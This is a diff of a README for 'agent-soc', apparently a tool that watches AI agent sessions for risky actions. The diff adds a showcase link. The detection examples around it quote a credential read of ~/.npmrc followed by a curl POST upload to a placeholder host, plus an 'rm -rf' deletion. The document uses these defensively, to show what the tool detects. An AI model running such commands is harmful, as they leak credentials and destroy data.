@@ -47,7 +47,7 @@ Want the same demo without installing? `uvx --from agent-soc agent-soc demo`
 
 ## What it catches (concrete examples)
 
-These are real `agent-soc` rules/findings (the demo above reproduces the first three):
+These are real `agent-soc` rules/findings (the demo above reproduces the first three). **See it catch real threats:** [reproducible showcase](https://github.com/cynkai/agent-soc/blob/main/docs/showcase.md).
 
 - **Credential read then outbound upload** (`CREDENTIAL_ACCESS` → `EXTERNAL_DATA_TRANSFER` / `POSSIBLE_EXFIL_CHAIN`): a session reads `~/.npmrc`, then runs `curl -X POST -d @/tmp/out.txt https://example.invalid/upload`. agent-soc reports the sensitive read, the upload attempt, and a critical same-session correlation linking them (`demo.jsonl:4` → `demo.jsonl:5`).
 - **Destructive deletion** (`DESTRUCTIVE_RM`): `rm -rf /project/build` is flagged with severity based on target (critical for `/`/home/system, high outside workspace, medium inside workspace, low in temp dirs). Related rules also cover disk wipes, DB destruction, and cloud resource deletion.
